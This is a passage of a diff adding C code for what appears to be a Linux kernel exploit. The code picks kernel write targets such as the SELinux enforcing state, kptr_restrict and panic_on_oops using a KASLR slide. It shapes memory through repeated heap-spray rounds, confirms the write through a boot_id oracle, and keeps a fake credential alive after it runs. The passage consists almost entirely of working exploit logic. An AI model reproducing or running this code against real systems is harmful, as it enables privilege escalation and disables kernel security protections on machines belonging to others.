+            target = KERN_TEXT + g_slide + OFF_SYSCTL_BOOTID;
+        else if (!strcmp(tw, "panic"))
+            target = KERN_TEXT + g_slide + OFF_PANIC_ON_OOPS;  /* +0x1c too */
+        else if (!strcmp(tw, "kptr"))
+            target = KERN_TEXT + g_slide + OFF_KPTR_RESTRICT;
+        else if (!strcmp(tw, "enforcing"))
+            target = KERN_TEXT + g_slide + OFF_SELINUX_STATE;
+        else if (!strncmp(tw, "addr:", 5))
+            target = strtoull(tw + 5, NULL, 0);
+        else {
+            fprintf(stderr, "unknown --target %s\n", tw);
+            usage();
+            return 2;
+        }
+    }
+    if (!target && !cfg.dry) {
+        usage();
+        return 2;
+    }
+
+    setvbuf(stdout, NULL, _IONBF, 0);
+    {
+        /* one page shared across fork() and the CLONE_VM helpers */
+        void *sh = mmap(NULL, PAGE, PROT_READ | PROT_WRITE,
+                        MAP_SHARED | MAP_ANONYMOUS, -1, 0);
+        if (sh == MAP_FAILED) {
+            fprintf(stderr, "shared page: %d\n", errno);
+            return 2;
+        }
+        g_ham = sh;
+        g_ham_stop = 0;
+    }
+    prctl(PR_SET_THP_DISABLE, 1, 0, 0, 0);
+    /* keep the process resident: we hold many pages/threads */
+    {
+        struct rlimit rl = { RLIM_INFINITY, RLIM_INFINITY };
+        setrlimit(RLIMIT_MEMLOCK, &rl);
+        setrlimit(RLIMIT_NOFILE, &rl);
+        setrlimit(RLIMIT_NPROC, &rl);
+    }
+
+    cfg.target = target;
+
+    read_bootid(before, sizeof(before));
+    logf_("slide=%#llx target=%#llx spray=%d prefill=%d rcu=%dms\n",
+          g_slide, target, cfg.spray, cfg.prefill, cfg.rcu_wait_ms);
+    logf_("boot_id before: %s", before);
+
+    int done = 0;
+    for (int r = 0; r < rounds && !done; r++) {
+        done = run_round(&cfg, r);
+        if (!done) {
+            /* a miss leaves the cache dirty; shape it again next round */
+            free_prefill();
+            churn_timers(CHURN);
+            usleep(20000);
+        }
+    }
+    free_prefill();
+
+    read_bootid(after, sizeof(after));
+    logf_("boot_id after : %s", after);
+    if (strcmp(before, after) != 0)
+        logf_("[+] ORACLE CHANGED -- the write landed\n");
+    else
+        logf_("[-] oracle unchanged (miss, or the value/offset is wrong)\n");
+
+    /* keep the spray alive for a little while: a fake cred must outlive us */
+    if (done)
+        sleep(30);
+    return done ? 0 : 1;
+}
